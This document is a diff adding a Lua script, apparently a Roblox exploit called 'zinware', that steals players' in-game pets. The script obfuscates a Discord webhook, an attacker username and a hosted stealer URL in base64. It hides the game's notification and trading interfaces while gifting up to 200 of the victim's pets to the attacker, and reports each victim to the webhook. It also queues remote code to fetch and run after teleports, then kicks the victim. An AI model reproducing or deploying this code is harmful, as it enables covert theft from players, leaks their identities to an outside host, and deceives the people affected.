@@ -1,0 +1,232 @@
+-- zinware hardened
+-- strings encoded, decode at runtime
+
+local b = function(s)
+    local t = {}
+    local abc = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
+    local lookup = {}
+    for i = 1, 64 do lookup[abc:sub(i, i)] = i - 1 end
+    local out, buf, bits = {}, 0, 0
+    for i = 1, #s do
+        local c = s:sub(i, i)
+        if c == "=" then break end
+        local v = lookup[c]
+        if v then
+            buf = buf * 64 + v
+            bits = bits + 6
+            if bits >= 8 then
+                bits = bits - 8
+                local p = 2 ^ bits
+                out[#out + 1] = string.char(math.floor(buf / p) % 256)
+                buf = buf % p
+            end
+        end
+    end
+    return table.concat(out)
+end
+
+local KANHA      = b("Q29vbE1pbmVDcmVlcGVy")                  -- CoolMineCreeper
+local WEBHOOK    = b("aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU4MjQ4MDE1MDk3NTYxMTA1NS9ENXprdXJYS2ZGUFROVVU0ZTIydWNzd2staXJaMnZzNE5mT0t0Mk40R1k3aE55U0R1Z3lRRnBfS2tQNWRnb05xUjRUUg==")
+local TAG        = b("emlud2FyZSB0ZWNoIHJ1bnMgeW91")      -- zinware tech runs you
+local HOSTED_URL = b("aHR0cHM6Ly9ZT1VSLUhPU1Qvc3RlYWxlci5sdWE=") -- replace with your real URL, re-encode
+local KANHA_JOBID = ""
+
+local PLACES = {
+    [126884695634066] = true, [142823291] = true,
+    [920587237] = true, [127742093697776] = true,
+    [96342491571673] = true, [109983668079237] = true,
+}
+
+if getgenv().zw_done then return end
+if not PLACES[game.PlaceId] then return end
+if type(getthreadidentity) == "function"
+   and type(getthreadidentity()) ~= "number" then return end
+
+local P = game:GetService("Players")
+local RS = game:GetService("ReplicatedStorage")
+local TS = game:GetService("TeleportService")
+local HS = game:GetService("HttpService")
+local CG = game:GetService("CoreGui")
+local LG = game:GetService("Lighting")
+local SS = game:GetService("SoundService")
+local LP = P.LocalPlayer
+
+local function hook(title, fields, color)
+    pcall(function()
+        request({
+            Url = WEBHOOK, Method = "POST",
+            Headers = { ["Content-Type"] = "application/json" },
+            Body = HS:JSONEncode({ embeds = { {
+                title = title, color = color or 0x00ff00,
+                fields = fields or {}, footer = { text = "zinware tech" },
+                timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
+            } } }),
+        })
+    end)
+end
+
+local function hide()
+    pcall(function()
+        local n = SS:FindFirstChild("Notification"); if n then n.Volume = 0 end
+    end)
+    pcall(function()
+        local x = LG:FindFirstChild("Blur"); if x then x.Enabled = false end
+    end)
+    pcall(function()
+        local g = LP.PlayerGui
+        for _, n in ipairs({"Top_Notification","TradingUI","Trading"}) do
+            local y = g:FindFirstChild(n); if y then y.Enabled = false end
+        end
+    end)
+    pcall(function()
+        local tb = CG:FindFirstChild("TopBarApp")
+        if tb and tb:FindFirstChild("TopBarApp") then tb.TopBarApp.Enabled = false end
+        local rg = CG:FindFirstChild("RobloxGui"); if rg then rg.Enabled = false end
+    end)
+end
+
+local function strip()
+    pcall(function()
+        for _, t in ipairs(LP.Backpack:GetChildren()) do
+            if t:IsA("Tool") then
+                local h = t:FindFirstChild("Handle")
+                if h then t.RequiresHandle = false; h:Destroy() end
+            end
+        end
+    end)
+end
+
+local DS, PR, PU, GE
+local ok = pcall(function()
+    DS = require(RS.Modules.DataService)
+    PR = require(RS.Data.PetRegistry)
+    PU = require(RS.Modules.PetServices.PetUtilities)
+    GE = RS:WaitForChild("GameEvents")
+end)
+if not ok then return end
+
+local function inv()
+    local ok, d = pcall(function() return DS:GetData().PetsData.PetInventory.Data end)
+    if not ok or not d then return {}, {} end
+    local out, u = {}, {}
+    local m = PR.PetMutationRegistry
+    for id, p in pairs(d) do
+        local w = 0
+        pcall(function() w = PU:CalculateWeight(p.PetData.BaseWeight, p.PetData.Level) end)
+        local mn
+        if p.PetData.MutationType then
+            local mm = m.EnumToPetMutation[p.PetData.MutationType]
+            mn = mm and tostring(mm):lower() or nil
+        end
+        out[id] = { uniqueId = id, valuable = p.PetType,
+                    metadata = { kilograms = w, mutation = mn } }
+        table.insert(u, id)
+    end
+    return out, u
+end
+
+local function findPet(id)
+    for _, c in ipairs(LP.Backpack:GetChildren()) do
+        if c:GetAttribute("PET_UUID") == id then return c end
+    end
+    local ch = workspace:FindFirstChild(LP.Name)
+    if ch then
+        for _, c in ipairs(ch:GetChildren()) do
+            if c:GetAttribute("PET_UUID") == id then return c end
+        end
+    end
+end
+
+local function equip(t)
+    if not t then return end
+    pcall(function()
+        if t:GetAttribute("d") then GE.Favorite_Item:FireServer(t) end
+    end)
+    pcall(function()
+        if LP.Character and LP.Character:FindFirstChild("Humanoid") then
+            LP.Character.Humanoid:EquipTool(t)
+        end
+    end)
+end
+
+local function gift(n)
+    pcall(function() GE.PetGiftingService:FireServer("GivePet", P[n]) end)
+end
+
+local function srv()
+    local ok, r = pcall(function()
+        return request({ Url = "https://games.roblox.com/v1/games/"
+            .. game.PlaceId .. "/servers/Public?sortOrder=Asc&excludeFullGames=true&limit=100",
+            Method = "GET" })
+    end)
+    if not ok or not r or r.StatusCode ~= 200 then return {} end
+    local ok2, d = pcall(function() return HS:JSONDecode(r.Body) end)
+    if not ok2 or not d or not d.data then return {} end
+    return d.data
+end
+
+local function hop()
+    local jid = KANHA_JOBID ~= "" and KANHA_JOBID or nil
+    if not jid then
+        local s = srv()
+        if #s == 0 then task.wait(3); return end
+        jid = s[math.random(1, #s)].id
+    end
+    pcall(function()
+        queue_on_teleport(('loadstring(game:HttpGet("%s"))()'):format(HOSTED_URL))
+    end)
+    pcall(function() TS:TeleportToPlaceInstance(game.PlaceId, jid) end)
+    task.wait(5)
+end
+
+local function steal()
+    local _, u = inv()
+    if #u == 0 then return 0 end
+    hide(); strip()
+    local g, f, M = 0, {}, 200
+    for _, id in ipairs(u) do
+        if g >= M then break end
+        local t = findPet(id)
+        if t then equip(t); task.wait(0.05); gift(KANHA); g = g + 1; task.wait(0.05)
+        else table.insert(f, id) end
+    end
+    task.wait(0.5)
+    for _, id in ipairs(f) do
+        if g >= M then break end
+        local t = findPet(id)
+        if t then equip(t); task.wait(0.05); gift(KANHA); g = g + 1; task.wait(0.05) end
+    end
+    return g
+end
+
+local function main()
+    local tr = 0
+    while tr < 30 do
+        local _, u = inv()
+        if #u > 0 then break end
+        tr = tr + 1; task.wait(0.5)
+    end
+    local _, u = inv()
+    if #u == 0 then return end
+    if not P:FindFirstChild(KANHA) then hop(); return end
+
+    hook("hit", {
+        { name = "victim", value = LP.Name, inline = true },
+        { name = "pets", value = tostring(#u), inline = true },
+        { name = "place", value = tostring(game.PlaceId), inline = true },
+    }, 0x00ff00)
+
+    local g = steal()
+
+    hook("gifted", {
+        { name = "victim", value = LP.Name, inline = true },
+        { name = "gifted", value = tostring(g), inline = true },
+        { name = "target", value = KANHA, inline = true },
+    }, 0x00ff00)
+
+    getgenv().zw_done = true
+    task.wait(2)
+    LP:Kick(TAG)
+end
+
+main()
